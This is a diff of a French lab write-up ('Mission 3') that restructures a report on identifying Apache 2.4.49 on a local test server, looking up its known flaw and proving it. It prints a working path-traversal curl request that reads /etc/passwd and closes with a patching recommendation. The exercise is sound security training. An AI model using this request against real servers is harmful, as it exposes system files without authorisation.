@@ -134,12 +134,41 @@ Une fois connecté, la base peut être parcourue librement :
 
 ## Mission 3 — Une version, une CVE, une preuve
 
-Ici le but est d'identifier une vulnérabilité ou un risque pour le serveur due a ça version compromise, dans le laboratoire un sserveur apache a été lancé, le but était de trouver la version apache et potentielment de faille lié a cette version, dans un premier temps un curl va être fait afin d'identifier la version d'apache, : curl -sS -I http://127.0.0.1:8080/
-
-une fois fait nous pouvons voir le résultat et la version d'apache qui est apache 2.4.49, enuite le but est de voir si il y a des failles critiques lié a cette version en uutilisant : searchsploit apache 2.4.49, en effet il y en à en utilisant : curl -sS --path-as-is \ 'http://127.0.0.1:8080/icons/.%2e/.%2e/.%2e/.%2e/etc/passwd', je peux avoir accès a des fichier qui en temps normal ne sont pas public et cela démontre une exposition public de fichier, le but de l'adminitrateur ici va êtrede trouvé une version plus sur sans faille critique et de la mettre en ligne le plus rapidement possible.
-
-
-
+**Objectif :** identifier une version vulnérable d'Apache exposée dans le laboratoire, trouver la faille associée et en apporter la preuve.
+ 
+### Étape 1 — Identification de la version
+ 
+```bash
+curl -sS -I http://127.0.0.1:8080/
+```
+ 
+Le résultat des en-têtes HTTP révèle la version du serveur : **Apache 2.4.49**.
+ 
+### Étape 2 — Recherche de vulnérabilités connues
+ 
+```bash
+searchsploit apache 2.4.49
+```
+ 
+Cette version est associée à une faille critique connue, exploitable via un *path traversal*.
+ 
+### Étape 3 — Preuve d'exploitation
+ 
+```bash
+curl -sS --path-as-is \
+  'http://127.0.0.1:8080/icons/.%2e/.%2e/.%2e/.%2e/etc/passwd'
+```
+ 
+| Information | Détail |
+|---|---|
+| Version Apache | 2.4.49 |
+| Type de faille | Path Traversal / accès fichier arbitraire |
+| Fichier exposé | `/etc/passwd` |
+| Impact | Accès à des fichiers normalement non publics du serveur |
+ 
+**Constat :** la requête permet de lire des fichiers système en dehors de la racine web prévue, confirmant une exposition publique non voulue de fichiers sensibles.
+ 
+**Recommandation :** l'administrateur doit mettre à jour Apache vers une version corrigée (postérieure à la 2.4.49) ne présentant pas cette faille critique, et déployer ce correctif dans les plus brefs délais.
 
 
 ##  Une action pour moi
